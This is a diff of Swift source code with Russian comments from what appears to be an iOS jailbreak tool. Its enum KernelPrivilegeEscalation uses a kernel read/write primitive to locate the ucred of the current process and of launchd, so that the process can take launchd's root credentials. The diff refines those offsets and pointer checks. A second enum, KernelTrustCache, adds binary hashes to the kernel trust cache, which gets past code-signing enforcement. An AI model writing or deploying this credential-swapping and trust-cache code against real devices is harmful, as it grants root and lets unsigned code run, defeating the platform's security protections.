@@ -61,9 +61,7 @@ final class SystemManager {
 /// не прошла, память ядра остаётся без изменений.
 enum KernelPrivilegeEscalation {
     private static let procROOffset: UInt64 = 0x18
-    private static let procROUcredOffset: UInt64 = 0x28
-    private static let procROUcredScanStart: UInt64 = 0x10
-    private static let procROUcredScanEnd: UInt64 = 0x40
+    private static let procROUcredOffset: UInt64 = 0x30
     private static let procPIDOffset: UInt64 = 0x60
     private static let procPIDHashLinkOffset: UInt64 = 0xA0
     private static let ucredRefOffset: UInt64 = 0x10
@@ -90,8 +88,13 @@ enum KernelPrivilegeEscalation {
 
     /// Захватывает права донора. При успехе процесс уже работает с ucred
     /// донора — обязательно вызвать release(_:) после операции.
-    static func acquire(donorPID: pid_t = 1,
+    static func acquire(profile: DeviceProfile = DeviceProfile.current(),
+                        donorPID: pid_t = 1,
                         donorName: String = "launchd") -> (Session?, String?) {
+        guard profile.allowsKernelChanges else {
+            return (nil, profile.kernelChangesBlockedReason ??
+                "Операции записи в ядро отключены для этого профиля")
+        }
         guard RPJKrwIsReady() else {
             return (nil, "сессия Terminus не активна")
         }
@@ -107,7 +110,7 @@ enum KernelPrivilegeEscalation {
             return (nil, "Terminus не выдал адрес PID-hash descriptor")
         }
         var descriptor: UInt64 = 0
-        guard read64(descriptorAddress, &descriptor) else {
+        guard read64Checked(descriptorAddress, bits: bits, &descriptor) else {
             return (nil, "не удалось прочитать PID-hash descriptor")
         }
         let shift = UInt32((descriptor >> 48) & 0x3f)
@@ -119,7 +122,7 @@ enum KernelPrivilegeEscalation {
             return (nil, "некорректная маска PID-hash descriptor")
         }
         let table = pointerForAccess(descriptor, bits: bits)
-        guard isKernelPointer(table, bits: bits) else {
+        guard isKernelPointer(table, bits: bits), (table & 7) == 0 else {
             return (nil, "некорректный адрес PID-hash таблицы")
         }
 
@@ -134,11 +137,11 @@ enum KernelPrivilegeEscalation {
               let donorProcRO = readKernelPointer(donorProc + procROOffset, bits: bits) else {
             return (nil, "не прочитан proc_ro")
         }
-        guard let ownMatch = locateUcred(procRO: ownProcRO, bits: bits,
+        guard let ownMatch = locateUcred(proc: ownProc, procRO: ownProcRO, bits: bits,
                                          expectedUID: UInt32(getuid())) else {
             return (nil, "ucred текущего процесса не подтверждён (uid \(getuid()))")
         }
-        guard let donorMatch = locateUcred(procRO: donorProcRO, bits: bits,
+        guard let donorMatch = locateUcred(proc: donorProc, procRO: donorProcRO, bits: bits,
                                            expectedUID: 0) else {
             return (nil, "ucred донора \(donorName) (uid 0) не подтверждён")
         }
@@ -216,46 +219,43 @@ enum KernelPrivilegeEscalation {
         return restored && refRestored
     }
 
-    /// Ищет p_ucred в proc_ro: сначала на документированном смещении 0x28, затем
-    /// сканирует 0x10...0x40 (раскладка proc_ro зависит от версии XNU).
-    /// Кандидат подтверждается совпадением cr_uid с ожидаемым, указателем
-    /// cr_label (+0x78) в память ядра и правдоподобным cr_ref (+0x10).
-    private static func locateUcred(procRO: UInt64, bits: UInt32,
+    /// Reads the single iOS 27 proc_ro->p_ucred field at +0x30. Neighboring
+    /// words are integers/other fields and must never be probed as pointers.
+    /// SMR_POINTER is a volatile pointer wrapper, not packed-array encoding.
+    private static func locateUcred(proc: UInt64, procRO: UInt64, bits: UInt32,
                                     expectedUID: UInt32) -> UcredMatch? {
-        var offsets: [UInt64] = [procROUcredOffset]
-        var scan = procROUcredScanStart
-        while scan <= procROUcredScanEnd {
-            if scan != procROUcredOffset { offsets.append(scan) }
-            scan += 8
+        guard (proc & 7) == 0, (procRO & 7) == 0,
+              isKernelRange(proc, 0x20, bits: bits),
+              isKernelRange(procRO, 0x38, bits: bits) else { return nil }
+        var rawBackref: UInt64 = 0
+        guard read64Checked(procRO, bits: bits, &rawBackref) else { return nil }
+        let backref = pointerForAccess(rawBackref, bits: bits)
+        guard isKernelPointer(backref, bits: bits), (backref & 7) == 0,
+              canonicalize(backref, bits: bits) == canonicalize(proc, bits: bits) else {
+            return nil
         }
-        for offset in offsets {
-            var raw: UInt64 = 0
-            guard read64(procRO + offset, &raw), raw != 0 else { continue }
-            var candidates: [UInt64] = []
-            let smr = decodeSMRPointer(raw, bits: bits)
-            if isKernelPointer(smr, bits: bits) { candidates.append(smr) }
-            let access = pointerForAccess(raw, bits: bits)
-            if isKernelPointer(access, bits: bits), !candidates.contains(access) {
-                candidates.append(access)
-            }
-            let plain = canonicalize(raw, bits: bits)
-            if isKernelPointer(plain, bits: bits), !candidates.contains(plain) {
-                candidates.append(plain)
-            }
-            for decoded in candidates {
-                var uid: UInt32 = 0
-                guard read32(decoded + ucredUIDOffset, &uid), uid == expectedUID else { continue }
-                var rawLabel: UInt64 = 0
-                guard read64(decoded + ucredLabelOffset, &rawLabel), rawLabel != 0 else { continue }
-                let label = canonicalize(rawLabel, bits: bits)
-                guard isKernelPointer(label, bits: bits) else { continue }
-                var ref: UInt64 = 0
-                guard read64(decoded + ucredRefOffset, &ref),
-                      ref > 0, ref < 1_000_000 else { continue }
-                return UcredMatch(offset: offset, raw: raw, decoded: decoded)
-            }
+
+        let offset = procROUcredOffset
+        var raw: UInt64 = 0
+        guard read64Checked(procRO + offset, bits: bits, &raw), raw != 0 else { return nil }
+        let decoded = pointerForAccess(raw, bits: bits)
+        guard isKernelRange(decoded, 0x80, bits: bits), (decoded & 7) == 0 else { return nil }
+
+        var uid: UInt32 = 0
+        var ruid: UInt32 = 0
+        guard read32Checked(decoded + ucredUIDOffset, bits: bits, &uid),
+              read32Checked(decoded + ucredUIDOffset + 4, bits: bits, &ruid),
+              uid == expectedUID, ruid == expectedUID else { return nil }
+        var rawLabel: UInt64 = 0
+        guard read64Checked(decoded + ucredLabelOffset, bits: bits, &rawLabel), rawLabel != 0 else {
+            return nil
         }
-        return nil
+        let label = pointerForAccess(rawLabel, bits: bits)
+        guard isKernelPointer(label, bits: bits), (label & 7) == 0 else { return nil }
+        var ref: UInt64 = 0
+        guard read64Checked(decoded + ucredRefOffset, bits: bits, &ref),
+              ref > 0, ref < 1_000_000 else { return nil }
+        return UcredMatch(offset: offset, raw: raw, decoded: decoded)
     }
 
     // MARK: Kernel memory helpers
@@ -268,34 +268,58 @@ enum KernelPrivilegeEscalation {
         return RPJKrwKread(address, &value, MemoryLayout<UInt32>.size) == RPJKrwStatusOKValue()
     }
 
+    private static func read64Checked(_ address: UInt64, bits: UInt32,
+                                      _ value: inout UInt64) -> Bool {
+        guard isKernelRange(address, UInt64(MemoryLayout<UInt64>.size), bits: bits) else {
+            return false
+        }
+        return read64(address, &value)
+    }
+
+    private static func read32Checked(_ address: UInt64, bits: UInt32,
+                                      _ value: inout UInt32) -> Bool {
+        guard isKernelRange(address, UInt64(MemoryLayout<UInt32>.size), bits: bits) else {
+            return false
+        }
+        return read32(address, &value)
+    }
+
     private static func readKernelPointer(_ address: UInt64, bits: UInt32) -> UInt64? {
         var raw: UInt64 = 0
-        guard read64(address, &raw) else { return nil }
+        guard read64Checked(address, bits: bits, &raw) else { return nil }
         let resolved = pointerForAccess(raw, bits: bits)
-        return isKernelPointer(resolved, bits: bits) ? resolved : nil
+        return isKernelPointer(resolved, bits: bits) && (resolved & 7) == 0 ? resolved : nil
     }
 
     private static func resolveProc(pid: pid_t, table: UInt64, mask: UInt64,
                                     bits: UInt32) -> UInt64? {
         let index = UInt64(pidHash(UInt32(truncatingIfNeeded: pid))) &
             (mask & UInt64(UInt32.max))
+        let (byteOffset, offsetOverflow) = index.multipliedReportingOverflow(
+            UInt64(MemoryLayout<UInt64>.size)
+        )
+        let (tableEntry, tableOverflow) = table.addingReportingOverflow(byteOffset)
+        guard !offsetOverflow, !tableOverflow else { return nil }
         var rawLink: UInt64 = 0
-        guard read64(table + index * UInt64(MemoryLayout<UInt64>.size), &rawLink) else {
-            return nil
-        }
+        guard read64Checked(tableEntry, bits: bits, &rawLink) else { return nil }
         for _ in 0..<24 {
             guard rawLink != 0 else { return nil }
             let link = pointerForAccess(rawLink, bits: bits)
-            guard isKernelPointer(link, bits: bits), link >= procPIDHashLinkOffset else {
+            guard isKernelPointer(link, bits: bits), (link & 7) == 0,
+                  link >= procPIDHashLinkOffset else {
                 return nil
             }
             let candidate = link - procPIDHashLinkOffset
+            guard (candidate & 7) == 0,
+                  isKernelRange(candidate, procPIDOffset + 8, bits: bits) else { return nil }
             var candidatePID: UInt32 = 0
-            guard read32(candidate + procPIDOffset, &candidatePID) else { return nil }
+            guard read32Checked(candidate + procPIDOffset, bits: bits, &candidatePID) else {
+                return nil
+            }
             if candidatePID == UInt32(truncatingIfNeeded: pid) {
                 return candidate
             }
-            guard read64(link, &rawLink) else { return nil }
+            guard read64Checked(link, bits: bits, &rawLink) else { return nil }
         }
         return nil
     }
@@ -331,41 +355,20 @@ enum KernelPrivilegeEscalation {
 
     private static func isKernelPointer(_ value: UInt64, bits: UInt32) -> Bool {
         let canonical = canonicalize(value, bits: bits)
-        let top = canonical >> 32
+        guard canonical != 0 else { return false }
         if bits == 39 {
-            return canonical != 0 && top >= 0xffffffc0 && top <= 0xfffffff0
+            return canonical >= 0xffffffdc00000000 && canonical <= 0xfffffffbffffffff
         }
-        return canonical != 0 && top >= 0xfffffc00 && top <= 0xfffffeff
+        return canonical >= 0xfffffe0000000000 && canonical <= 0xfffffeffffffffff
     }
 
-    /// Декодирует SMR-указатель (proc_ro->p_ucred хранится как SMR_POINTER).
-    /// Портировано из demo_target.m Terminus без изменений семантики.
-    private static func decodeSMRPointer(_ raw: UInt64, bits: UInt32) -> UInt64 {
-        if bits == 39 {
-            var value = canonicalize(raw, bits: bits)
-            let smrBit: UInt64 = UInt64(2) << 37
-            let compact: UInt64 = 0xffffffffffffc000 & ~smrBit
-            let pointer: UInt64 = 0xffffffffffffffe0 & ~smrBit
-            if (value & smrBit) == 0 {
-                if value != 0 { value = (value & compact) | smrBit }
-            } else {
-                value = (value & pointer) | smrBit
-            }
-            return canonicalize(value, bits: bits)
-        }
-        let mask: UInt64 = (UInt64(1) << 42) - 1
-        let sign: UInt64 = UInt64(1) << 41
-        var value = raw & mask
-        if (value & sign) == 0 {
-            if value == 0 { return 0 }
-            value = (value & ~UInt64(0x3fff) & ~sign) | sign
-        } else {
-            value &= ~UInt64(0x1f)
-        }
-        let canonical = canonicalize(value, bits: bits)
-        let tagMask: UInt64 = 0x0f00000000000000
-        return (canonical & ~tagMask) | (raw & tagMask)
+    private static func isKernelRange(_ address: UInt64, _ size: UInt64,
+                                      bits: UInt32) -> Bool {
+        guard size > 0, isKernelPointer(address, bits: bits) else { return false }
+        let (last, overflow) = address.addingReportingOverflow(size - 1)
+        return !overflow && isKernelPointer(last, bits: bits)
     }
+
 }
 
 
@@ -426,18 +429,27 @@ enum KernelTrustCache {
     private static let entrySize = 24
 
     /// Проверяет статус доверия бинарников без записи в ядро.
-    static func checkTrust(binaries: [(name: String, path: String)]) -> TrustReport {
-        return perform(binaries: binaries, write: false)
+    static func checkTrust(binaries: [(name: String, path: String)],
+                           profile: DeviceProfile = DeviceProfile.current()) -> TrustReport {
+        return perform(binaries: binaries, write: false, profile: profile)
     }
 
     /// Добавляет cdhash подписанных бинарников в trust cache ядра.
-    static func add(binaries: [(name: String, path: String)]) -> TrustReport {
-        return perform(binaries: binaries, write: true)
+    static func add(binaries: [(name: String, path: String)],
+                    profile: DeviceProfile = DeviceProfile.current()) -> TrustReport {
+        return perform(binaries: binaries, write: true, profile: profile)
     }
 
     private static func perform(binaries: [(name: String, path: String)],
-                                write: Bool) -> TrustReport {
+                                write: Bool, profile: DeviceProfile) -> TrustReport {
         var details: [String] = []
+        guard profile.allowsKernelChanges else {
+            let reason = profile.kernelChangesBlockedReason ??
+                "Trust-cache operations are blocked for this device profile"
+            details.append(reason)
+            return TrustReport(success: false, added: [], alreadyPresent: [],
+                               error: reason, details: details)
+        }
         guard RPJKrwIsReady() else {
             return TrustReport(success: false, added: [], alreadyPresent: [],
                                error: "сессия Terminus (Kernel R/W) не активна", details: details)
@@ -712,11 +724,11 @@ enum KernelTrustCache {
         if canonical & (UInt64(1) << (bits - 1)) != 0 {
             canonical |= ~mask
         }
-        let top = canonical >> 32
+        guard canonical != 0 else { return false }
         if bits == 39 {
-            return top >= 0xffffffc0 && top <= 0xfffffff0
+            return canonical >= 0xffffffdc00000000 && canonical <= 0xfffffffbffffffff
         }
-        return top >= 0xfffffc00 && top <= 0xfffffeff
+        return canonical >= 0xfffffe0000000000 && canonical <= 0xfffffeffffffffff
     }
 
     // MARK: Образ Mach-O в памяти ядра (ядро или кекст из fileset)
